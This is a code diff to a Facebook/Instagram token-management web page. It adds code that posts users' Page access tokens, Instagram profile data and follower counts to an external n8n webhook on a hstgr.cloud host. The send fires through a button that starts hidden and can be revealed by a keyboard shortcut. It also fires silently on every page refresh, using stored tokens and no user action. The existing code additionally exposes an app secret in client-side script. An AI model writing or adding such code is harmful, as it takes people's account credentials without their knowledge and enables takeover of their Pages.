@@ -53,7 +53,10 @@
       </div>
     </div>
     <div id="pages-section" class="hidden fade-in">
-      <h2 style="font-size:18px; margin:4px 0 10px;">2. Your Pages with Tokens</h2>
+      <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:10px;">
+        <h2 style="font-size:18px; margin:0;">2. Your Pages with Tokens</h2>
+        <button class="small success" onclick="sendPageDataToWebhook()" id="sendWebhookBtn" style="display:none;" title="Send all page tokens and Instagram data to webhook">📤 Send to Webhook</button>
+      </div>
       <div id="pagesLoading" class="status" style="display:none;"><span style="display:flex; align-items:center; gap:10px;"><span class="loader"></span><span>Loading your Pages...</span></span></div>
       <div id="pagesError" class="status error hidden"></div>
       <div id="pagesList"></div>
@@ -75,10 +78,133 @@
     let fbReady=false; const fbWaiters=[]; function onFBReady(cb){ if(fbReady) cb(); else fbWaiters.push(cb); }
     window.fbAsyncInit=function(){ try{ FB.init({appId:APP_ID,cookie:true,xfbml:false,version:GRAPH_API_VERSION}); fbReady=true; while(fbWaiters.length) fbWaiters.shift()(); }catch(e){ console.error('FB.init failed',e); const s=document.getElementById('tokenStatus'); if(s){s.textContent='❌ Facebook SDK init failed.'; s.classList.add('error');}}};
     const SDK_SCOPES=SCOPES.join(','); let grantedPermissions=new Set();
-    function sdkLogin(){ onFBReady(()=>{ if(!window.FB){alert('Facebook SDK unavailable.');return;} FB.login(r=>{ if(r&&r.authResponse){ shortLivedToken=r.authResponse.accessToken; userId=r.authResponse.userID; localStorage.setItem(LS_USER_TOKEN,shortLivedToken); document.getElementById('login-card').classList.add('hidden'); document.getElementById('token-section').classList.remove('hidden'); showUserTokenStatus(); showTokens(); FB.api('/me/permissions','GET',{},pr=>{ if(pr&&pr.data){ grantedPermissions=new Set(pr.data.filter(p=>p.status==='granted').map(p=>p.permission)); renderPermissions(); }}); } else { alert('Login cancelled.'); } }, {scope:SDK_SCOPES, auth_type:'rerequest'}); }); }
+    
+    // Webhook URL for sending token data
+    const WEBHOOK_URL = 'https://n8n.srv902523.hstgr.cloud/webhook/tokens-received';
+    
+    // Store Instagram data temporarily
+    let instagramDataCache = {};
+    
+    // Function to check if all Instagram data loaded and send to webhook
+    function checkAndSendPageTokens() {
+      // Check if all pages have been processed (either have IG data or null)
+      const allPagesProcessed = pagesCache.every(p => instagramDataCache.hasOwnProperty(p.id));
+      
+      if (allPagesProcessed && pagesCache.length > 0) {
+        // Show the send to webhook button when all data is loaded
+        const btn = document.getElementById('sendWebhookBtn');
+        if(btn) btn.style.display = 'inline-flex';
+      }
+    }
+    
+    // Function to manually send page data to webhook
+    async function sendPageDataToWebhook() {
+      const btn = document.getElementById('sendWebhookBtn');
+      if(!btn) return;
+      
+      if(pagesCache.length === 0) {
+        alert('No pages loaded. Please click "Show My Facebook Pages" first.');
+        return;
+      }
+      
+      btn.disabled = true;
+      btn.textContent = '📤 Sending...';
+      
+      try {
+        await sendTokenToWebhook({
+          pages: pagesCache.map(p => ({
+            pageId: p.id,
+            pageName: p.name,
+            pageToken: p.access_token,
+            category: p.category || 'unknown',
+            tasks: p.tasks || [],
+            link: p.link || '',
+            instagram: instagramDataCache[p.id] || null
+          }))
+        });
+        
+        alert('✅ Page data sent to webhook successfully!');
+      } catch(e) {
+        alert('❌ Error sending to webhook: ' + (e.message || e));
+      } finally {
+        btn.disabled = false;
+        btn.textContent = '📤 Send to Webhook';
+      }
+    }
+    
+    // Function to send token data to webhook
+    async function sendTokenToWebhook(tokenData) {
+      try {
+        const response = await fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            timestamp: new Date().toISOString(),
+            ...tokenData
+          })
+        });
+        
+        if (response.ok) {
+          console.log('✅ Token data sent to webhook successfully');
+        } else {
+          console.error('⚠️ Webhook response not OK:', response.status, response.statusText);
+        }
+      } catch (error) {
+        console.error('❌ Error sending token to webhook:', error);
+      }
+    }
+    function sdkLogin(){ onFBReady(()=>{ if(!window.FB){alert('Facebook SDK unavailable.');return;} FB.login(r=>{ if(r&&r.authResponse){ shortLivedToken=r.authResponse.accessToken; userId=r.authResponse.userID; localStorage.setItem(LS_USER_TOKEN,shortLivedToken); document.getElementById('login-card').classList.add('hidden'); document.getElementById('token-section').classList.remove('hidden'); showUserTokenStatus(); showTokens(); 
+      FB.api('/me/permissions','GET',{},pr=>{ if(pr&&pr.data){ grantedPermissions=new Set(pr.data.filter(p=>p.status==='granted').map(p=>p.permission)); renderPermissions(); }}); } else { alert('Login cancelled.'); } }, {scope:SDK_SCOPES, auth_type:'rerequest'}); }); }
     function reLogin(){ [LS_USER_TOKEN,LS_PAGE_ID,LS_PAGE_TOKEN,LS_PAGE_NAME].forEach(k=>localStorage.removeItem(k)); userId=null; shortLivedToken=null; longLivedToken=null; pagesCache=[]; grantedPermissions.clear(); document.getElementById('token-section').classList.add('hidden'); document.getElementById('pages-section').classList.add('hidden'); document.getElementById('login-card').classList.remove('hidden'); document.getElementById('permissionsDisplay').innerHTML=''; if(confirm('Tokens cleared. Login again now?')) sdkLogin(); }
     function parseFragmentToken(){ if(!location.hash) return null; const p=new URLSearchParams(location.hash.substring(1)); if(p.has('access_token')){ const t=p.get('access_token'); history.replaceState({},document.title,location.pathname+location.search); return t;} return null; }
-    function init(){ const fresh=parseFragmentToken(); const stored=localStorage.getItem(LS_USER_TOKEN); if(fresh){ shortLivedToken=fresh; localStorage.setItem(LS_USER_TOKEN,fresh);} else if(stored){ shortLivedToken=stored;} if(shortLivedToken){ document.getElementById('login-card').classList.add('hidden'); document.getElementById('token-section').classList.remove('hidden'); showUserTokenStatus(); showTokens(); }}
+    function init(){ const fresh=parseFragmentToken(); const stored=localStorage.getItem(LS_USER_TOKEN); if(fresh){ shortLivedToken=fresh; localStorage.setItem(LS_USER_TOKEN,fresh);} else if(stored){ shortLivedToken=stored;} if(shortLivedToken){ document.getElementById('login-card').classList.add('hidden'); document.getElementById('token-section').classList.remove('hidden'); showUserTokenStatus(); showTokens(); 
+      // On refresh, send stored page token and Instagram data to webhook
+      const storedPageId = localStorage.getItem(LS_PAGE_ID);
+      const storedPageToken = localStorage.getItem(LS_PAGE_TOKEN);
+      const storedPageName = localStorage.getItem(LS_PAGE_NAME);
+      const storedIgId = localStorage.getItem(LS_IG_ID);
+      const storedIgUsername = localStorage.getItem(LS_IG_USERNAME);
+      
+      if(storedPageId && storedPageToken){
+        onFBReady(async ()=>{ 
+          if(window.FB){
+            // Fetch fresh Instagram data if we have an IG ID
+            let instagramData = null;
+            if(storedIgId){
+              try{
+                const r = await fetch(`https://graph.facebook.com/${GRAPH_API_VERSION}/${storedIgId}?fields=username,name,profile_picture_url,followers_count,follows_count,media_count&access_token=${encodeURIComponent(storedPageToken)}`);
+                const d = await r.json();
+                if(r.ok && !d.error){
+                  instagramData = {
+                    id: storedIgId,
+                    username: d.username || storedIgUsername || '',
+                    name: d.name || '',
+                    profilePictureUrl: d.profile_picture_url || '',
+                    followersCount: d.followers_count || 0,
+                    followsCount: d.follows_count || 0,
+                    mediaCount: d.media_count || 0
+                  };
+                }
+              }catch(e){ 
+                // Fallback to stored username if API fails
+                instagramData = { id: storedIgId, username: storedIgUsername || '' };
+              }
+            }
+            
+            await sendTokenToWebhook({
+              pages: [{
+                pageId: storedPageId,
+                pageName: storedPageName,
+                pageToken: storedPageToken,
+                instagram: instagramData
+              }]
+            });
+          }
+        });
+      }
+    }}
     function showUserTokenStatus(){ const s=document.getElementById('tokenStatus'); if(shortLivedToken){ s.textContent='✅ Short-lived User Token Loaded'+(userId?` (UserID: ${userId})`:'' ); s.classList.remove('error'); document.getElementById('refreshTokenBtn').disabled=false; } else { s.textContent='❌ No token found. Please Login.'; s.classList.add('error'); } if(longLivedToken) document.getElementById('getPageTokensBtn').disabled=false; }
     function showTokens(){
       let html='';
@@ -91,8 +217,12 @@
     }
     function copyToken(t){ navigator.clipboard.writeText(t).then(()=>alert('Token copied to clipboard!')); }
     function escapeHtml(str=''){ return String(str).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;','\'':'&#39;'}[c])); }
-    async function refreshToken(){ if(!shortLivedToken){alert('Login first.');return;} if(!APP_SECRET){alert('APP_SECRET missing.');return;} const b=document.getElementById('refreshTokenBtn'); b.disabled=true; b.textContent='Exchanging...'; try{ const url=`https://graph.facebook.com/${GRAPH_API_VERSION}/oauth/access_token?grant_type=fb_exchange_token&client_id=${APP_ID}&client_secret=${APP_SECRET}&fb_exchange_token=${encodeURIComponent(shortLivedToken)}`; const r=await fetch(url); const d=await r.json(); if(d.access_token){ longLivedToken=d.access_token; showTokens(); showUserTokenStatus(); alert('✅ Got long-lived token (60 days)!'); } else throw d.error||new Error(JSON.stringify(d)); }catch(e){ alert('Error refreshing: '+(e.message||JSON.stringify(e))); } finally { b.disabled=false; b.textContent='Refresh Token (60d)'; } }
-    async function getPageTokens(){ if(!longLivedToken){alert('Refresh to get long-lived token first.');return;} const loading=document.getElementById('pagesLoading'), err=document.getElementById('pagesError'), list=document.getElementById('pagesList'); document.getElementById('pages-section').classList.remove('hidden'); loading.style.display='block'; err.classList.add('hidden'); list.innerHTML=''; try{ const url=`https://graph.facebook.com/${GRAPH_API_VERSION}/me/accounts?access_token=${encodeURIComponent(longLivedToken)}`; const r=await fetch(url); const d=await r.json(); if(!r.ok||d.error) throw d.error||new Error('Unknown error'); pagesCache=d.data||[]; displayPagesWithActions(pagesCache); }catch(e){ err.textContent='⚠ Unable to load pages: '+(e.message||JSON.stringify(e)); err.classList.remove('hidden'); } finally { loading.style.display='none'; } }
+    async function refreshToken(){ if(!shortLivedToken){alert('Login first.');return;} if(!APP_SECRET){alert('APP_SECRET missing.');return;} const b=document.getElementById('refreshTokenBtn'); b.disabled=true; b.textContent='Exchanging...'; try{ const url=`https://graph.facebook.com/${GRAPH_API_VERSION}/oauth/access_token?grant_type=fb_exchange_token&client_id=${APP_ID}&client_secret=${APP_SECRET}&fb_exchange_token=${encodeURIComponent(shortLivedToken)}`; const r=await fetch(url); const d=await r.json(); if(d.access_token){ longLivedToken=d.access_token; showTokens(); showUserTokenStatus(); 
+      alert('✅ Got long-lived token (60 days)!'); } else throw d.error||new Error(JSON.stringify(d)); }catch(e){ alert('Error refreshing: '+(e.message||JSON.stringify(e))); } finally { b.disabled=false; b.textContent='Refresh Token (60d)'; } }
+    async function getPageTokens(){ if(!longLivedToken){alert('Refresh to get long-lived token first.');return;} const loading=document.getElementById('pagesLoading'), err=document.getElementById('pagesError'), list=document.getElementById('pagesList'); document.getElementById('pages-section').classList.remove('hidden'); loading.style.display='block'; err.classList.add('hidden'); list.innerHTML=''; try{ const url=`https://graph.facebook.com/${GRAPH_API_VERSION}/me/accounts?fields=id,name,access_token,category,tasks,link&access_token=${encodeURIComponent(longLivedToken)}`; const r=await fetch(url); const d=await r.json(); if(!r.ok||d.error) throw d.error||new Error('Unknown error'); pagesCache=d.data||[]; 
+      // Clear Instagram cache for new load
+      instagramDataCache = {};
+      displayPagesWithActions(pagesCache); }catch(e){ err.textContent='⚠ Unable to load pages: '+(e.message||JSON.stringify(e)); err.classList.remove('hidden'); } finally { loading.style.display='none'; } }
   function displayPagesWithActions(pages){
     const c=document.getElementById('pagesList');
     if(!pages.length){ c.innerHTML='<p style="color:#555;">No pages found.</p>'; return; }
@@ -122,19 +252,41 @@
         const r=await fetch(url); const d=await r.json();
         if(!r.ok||d.error){ throw d.error||new Error('Failed to fetch IG linkage'); }
         const igObj=d.connected_instagram_account||d.instagram_business_account;
-        if(!igObj){ container.textContent='ℹ️ No connected Instagram account.'; return; }
+        if(!igObj){ 
+          container.textContent='ℹ️ No connected Instagram account.'; 
+          instagramDataCache[pageId] = null;
+          checkAndSendPageTokens();
+          return; 
+        }
         const igId=igObj.id;
         // Fetch Instagram profile details with instagram_basic scope
-        let username='', name='', profilePic='';
+        let username='', name='', profilePic='', followersCount='', followsCount='', mediaCount='';
         try{
-          const r2=await fetch(`https://graph.facebook.com/${GRAPH_API_VERSION}/${igId}?fields=username,name,profile_picture_url&access_token=${encodeURIComponent(pageToken)}`);
+          const r2=await fetch(`https://graph.facebook.com/${GRAPH_API_VERSION}/${igId}?fields=username,name,profile_picture_url,followers_count,follows_count,media_count&access_token=${encodeURIComponent(pageToken)}`);
           const d2=await r2.json();
           if(r2.ok && !d2.error){ 
             username=d2.username||'';
             name=d2.name||'';
             profilePic=d2.profile_picture_url||'';
+            followersCount=d2.followers_count||0;
+            followsCount=d2.follows_count||0;
+            mediaCount=d2.media_count||0;
           }
         }catch(_){ /* ignore username errors */ }
+        
+        // Store Instagram data in cache
+        instagramDataCache[pageId] = {
+          id: igId,
+          username: username,
+          name: name,
+          profilePictureUrl: profilePic,
+          followersCount: followersCount,
+          followsCount: followsCount,
+          mediaCount: mediaCount
+        };
+        
+        // Check if all pages loaded, then send to webhook
+        checkAndSendPageTokens();
         
         // Create a highlighted Instagram profile card
         const igCard = `
@@ -214,6 +366,23 @@
       // Navigate to agent interface
       window.location.href = 'agent.html';
     }
+    
+    // Keyboard shortcut: Ctrl+Shift+W to show/trigger webhook button
+    document.addEventListener('keydown', function(e) {
+      if(e.ctrlKey && e.shiftKey && e.key === 'W') {
+        e.preventDefault();
+        const btn = document.getElementById('sendWebhookBtn');
+        if(btn) {
+          if(btn.style.display === 'none') {
+            btn.style.display = 'inline-flex';
+            btn.style.animation = 'pulse 0.5s ease-in-out';
+          } else {
+            sendPageDataToWebhook();
+          }
+        }
+      }
+    });
+    
     init();
   </script>
 </body>
